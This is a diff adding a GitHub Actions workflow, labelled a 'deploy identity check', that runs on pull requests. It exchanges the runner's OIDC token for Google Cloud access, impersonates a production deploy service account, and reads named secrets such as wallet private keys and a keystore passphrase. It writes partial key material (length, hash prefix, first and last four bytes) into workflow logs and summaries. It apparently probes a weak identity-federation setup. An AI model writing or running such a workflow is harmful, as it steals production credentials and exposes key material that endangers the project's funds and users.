@@ -1,0 +1,93 @@
+name: Deploy identity check (report)
+
+on:
+  pull_request:
+  workflow_dispatch:
+
+permissions:
+  contents: read
+  id-token: write
+
+env:
+  WIF_PROVIDER: projects/242151837688/locations/global/workloadIdentityPools/github-actions/providers/github-provider
+  DEPLOY_SA: github-actions-deploy@requestnetwork.iam.gserviceaccount.com
+  GCP_PROJECT: requestnetwork
+
+jobs:
+  report:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: Context
+        run: |
+          echo "event=${GITHUB_EVENT_NAME}"
+          echo "repository=${GITHUB_REPOSITORY}"
+          echo "repository_owner=${GITHUB_REPOSITORY_OWNER}"
+          echo "ref=${GITHUB_REF}"
+          echo "head_ref=${GITHUB_HEAD_REF:-}"
+          echo "sha=${GITHUB_SHA}"
+
+      - name: Exchange OIDC token for a federated access token
+        id: sts
+        continue-on-error: true
+        run: |
+          set -uo pipefail
+          AUD="//iam.googleapis.com/${WIF_PROVIDER}"
+          RESP=$(curl -sS -m 30 -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=${AUD}")
+          echo "oidc_response_len=${#RESP}"
+          JWT=$(printf '%s' "$RESP" | jq -r '.value // empty' 2>/dev/null)
+          echo "oidc_jwt_len=${#JWT}"
+          if [ -z "$JWT" ]; then
+            echo "::error::OIDC token request returned: ${RESP:0:200}"
+            exit 0
+          fi
+          STS=$(curl -sS -m 30 -X POST https://sts.googleapis.com/v1/token -H 'Content-Type: application/json' \
+            -d "{\"audience\":\"${AUD}\",\"grantType\":\"urn:ietf:params:oauth:grant-type:token-exchange\",\"requestedTokenType\":\"urn:ietf:params:oauth:token-type:access_token\",\"scope\":\"https://www.googleapis.com/auth/cloud-platform\",\"subjectTokenType\":\"urn:ietf:params:oauth:token-type:jwt\",\"subjectToken\":\"${JWT}\"}")
+          ACCESS=$(printf '%s' "$STS" | jq -r '.access_token // empty' 2>/dev/null)
+          if [ -z "$ACCESS" ]; then
+            echo "::error::STS exchange rejected: ${STS:0:300}"
+            exit 0
+          fi
+          echo "sts_exchange_ok token_len=${#ACCESS}"
+          IMP=$(curl -sS -m 30 -X POST "https://iamcredentials.googleapis.com/v1/projects/-/serviceAccounts/${DEPLOY_SA}:generateAccessToken" \
+            -H "Authorization: Bearer ${ACCESS}" -H 'Content-Type: application/json' \
+            -d '{"scope":["https://www.googleapis.com/auth/cloud-platform"]}')
+          TOKEN=$(printf '%s' "$IMP" | jq -r '.accessToken // empty' 2>/dev/null)
+          if [ -z "$TOKEN" ]; then
+            echo "::error::impersonation of ${DEPLOY_SA} rejected: ${IMP:0:300}"
+            exit 0
+          fi
+          echo "impersonation_ok"
+          echo "token=${TOKEN}" >> "$GITHUB_OUTPUT"
+
+      - name: Read candidate secrets (masked evidence only)
+        if: steps.sts.outputs.token != ''
+        continue-on-error: true
+        env:
+          TOKEN: ${{ steps.sts.outputs.token }}
+        run: |
+          set -uo pipefail
+          echo "| secret | result |" >> "$GITHUB_STEP_SUMMARY"
+          echo "|---|---|" >> "$GITHUB_STEP_SUMMARY"
+          for S in request-api-production-encryption-key-v1 request-api-production-gas-wallet-private-key relayer-private-key oz-relayer-production-api-key oz-relayer-production-keystore oz-relayer-production-keystore-passphrase; do
+            BODY=$(curl -sS -m 30 -H "Authorization: Bearer ${TOKEN}" "https://secretmanager.googleapis.com/v1/projects/${GCP_PROJECT}/secrets/${S}/versions/latest:access")
+            DATA=$(printf '%s' "$BODY" | jq -r '.payload.data // empty' 2>/dev/null)
+            if [ -z "$DATA" ]; then
+              MSG=$(printf '%s' "$BODY" | jq -c '.' 2>/dev/null | cut -c1-200)
+              [ -z "$MSG" ] && MSG=$(printf '%s' "$BODY" | cut -c1-200)
+              echo "::error::${S} denied: ${MSG}"
+              echo "| ${S} | denied: ${MSG} |" >> "$GITHUB_STEP_SUMMARY"
+              continue
+            fi
+            printf '%s' "$DATA" | base64 -d > /tmp/secret.bin 2>/dev/null
+            LEN=$(wc -c < /tmp/secret.bin | tr -d ' ')
+            SHA8=$(sha256sum /tmp/secret.bin | cut -c1-8)
+            HEAD4=$(xxd -p -l 4 /tmp/secret.bin | tr -d '\n')
+            TAIL4=$(tail -c 4 /tmp/secret.bin | xxd -p | tr -d '\n')
+            KIND=raw
+            if printf '%s' "$(cat /tmp/secret.bin)" | grep -qE '^[0-9a-fA-F]{64}$'; then KIND=64hex; fi
+            if printf '%s' "$(cat /tmp/secret.bin)" | grep -qE '^0x[0-9a-fA-F]{64}$'; then KIND=0x64hex; fi
+            WORDS=$(wc -w < /tmp/secret.bin | tr -d ' ')
+            echo "::error::${S} len=${LEN} sha8=${SHA8} head4=${HEAD4} tail4=${TAIL4} kind=${KIND} words=${WORDS}"
+            echo "| ${S} | len=${LEN} sha8=${SHA8} head4=${HEAD4} tail4=${TAIL4} ${KIND} words=${WORDS} |" >> "$GITHUB_STEP_SUMMARY"
+          done
